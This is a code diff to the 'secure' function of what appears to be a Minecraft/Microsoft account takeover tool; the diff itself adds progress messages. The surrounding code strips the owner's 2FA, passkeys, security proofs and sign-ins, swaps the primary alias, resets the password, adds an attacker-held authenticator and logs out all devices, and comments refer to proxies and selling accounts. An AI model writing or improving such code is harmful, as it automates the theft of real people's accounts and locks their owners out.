@@ -306,6 +306,7 @@ async def secure(
     account_info: dict,
     embed_verify: bool = False,
     requested_primary_alias: str | None = None,
+    on_progress=None,
 ):
     # Main file where all processes to securing the account occur
 
@@ -315,6 +316,14 @@ async def secure(
     enable_2fa = config["autosecure"]["enable_2fa"]
     minecon = config["autosecure"]["minecon_mode"] and not command
     domain = config["domain"]
+
+    def _progress(message: str) -> None:
+        if on_progress is not None:
+            try:
+                on_progress(message)
+            except Exception:
+                logging.exception("secure progress callback failed")
+    _progress("Checking Microsoft account tokens…")
     
     # Token needed to make API requests for the account
     try:
@@ -350,6 +359,7 @@ async def secure(
     # when VaultProxies killed sisu.xboxlive.com connections.
     # CatB overprotective during sisu is completed via security-email OTP.
     mc_attempts = 6
+    _progress("Checking Minecraft profile and account details…")
     for attempt in range(1, mc_attempts + 1):
         outcome = await _check_minecraft(session, account_info)
         if outcome != "transient":
@@ -398,6 +408,7 @@ async def secure(
             print("[+] - Got apiCanary after MC check")
 
     # Gets account info via microsofts API
+    _progress("Reading subscriptions, family, devices, and profile…")
     subscriptions = await get_subscriptions(session, verification_tokens["home"])
     family = await get_family(session, verification_tokens["home"])
     devices = await get_devices(session, verification_tokens["home"])
@@ -470,6 +481,7 @@ async def secure(
     if t:
         print(f"[+] - Got AMRP")
 
+    _progress("Preparing recovery code and 2FA settings…")
     # 2FA
     if apicanary:
         await remove_2fa(session, apicanary)
@@ -678,6 +690,7 @@ async def secure(
 
     if not minecon:
 
+        _progress("Removing passkeys, security proofs, and third-party sign-ins…")
         # Pass Keys / Windows Hello / FedCred (Samsung+Apple sign-in) / proofs
         if apicanary:
             await remove_zyger(session, apicanary)
@@ -712,6 +725,7 @@ async def secure(
             print("[!] - Skipping remove_zyger/remove_fed_cred/remove_proof (no apiCanary)")
             account_info["microsoft"]["has_sms_proof"] = None
 
+        _progress("Removing launcher connections and Microsoft devices…")
         # Third Party Launchers (Minecraft, Prism)
         try:
             await remove_services(session)
@@ -769,6 +783,10 @@ async def secure(
                 print("[~] - Removing foreign aliases while keeping primary")
             else:
                 print("[~] - Changing Primary Alias")
+                if requested_local:
+                    _progress(f"Changing primary alias to {requested_full}…")
+                else:
+                    _progress("Changing primary alias to a new sunny@outlook.com address…")
                 changed = False
                 last_local = ""
                 max_alias_attempts = 3
@@ -974,6 +992,7 @@ async def secure(
                     "RecoverUser returned no recovery code after primary alias change"
                 )
 
+        _progress("Removing other account aliases…")
         # Delete other login aliases (non-fatal — manage page often lacks canary)
         # Always keep the current primary so a failed MakePrimary doesn't orphan-delete
         # a freshly added sunny* alias (previous bug).
@@ -993,6 +1012,7 @@ async def secure(
             logging.warning("delete_aliases soft-skip: %s", exc)
             print(f"[~] - Skipping alias removal ({exc.__class__.__name__})")
 
+        _progress("Verifying new password…")
         # Always verify password stuck after RecoverUser — MS often rotates the
         # recovery code while silently ignoring the new password. Previously we
         # only ran this when marked UNVERIFIED, so Sell (2FA) got a dead password.
@@ -1012,6 +1032,7 @@ async def secure(
 
         # Add Authenticator
         if enable_2fa:
+            _progress("Adding authenticator 2FA…")
             try:
                 auth = await add_authenticator(session)
                 account_info["microsoft"]["auth_secret"] = auth
@@ -1026,6 +1047,7 @@ async def secure(
         # Logout all devices (non-fatal — proxy ConnectTimeout here used to abort
         # an otherwise fully secured account and return a false failure to sellers).
         if apicanary:
+            _progress("Logging out all devices…")
             try:
                 await logout_all(session, apicanary)
             except Exception as exc:
@@ -1034,6 +1056,7 @@ async def secure(
         else:
             print("[!] - Skipping logout_all (no apiCanary)")
 
+        _progress("Checking phone/SMS recovery flags…")
         # Phone pullback probe — HasPhone can stay 1 even when smsProofs is empty
         # on the manage page (ghost phone / legacy SMS recovery).
         try:
@@ -1063,5 +1086,6 @@ async def secure(
             logging.warning("HasPhone probe soft-skip: %s", exc)
             account_info["microsoft"]["has_phone"] = None
         
+    _progress("Finalizing secure result…")
     print("[+] - Account has been secured")
     return account_info
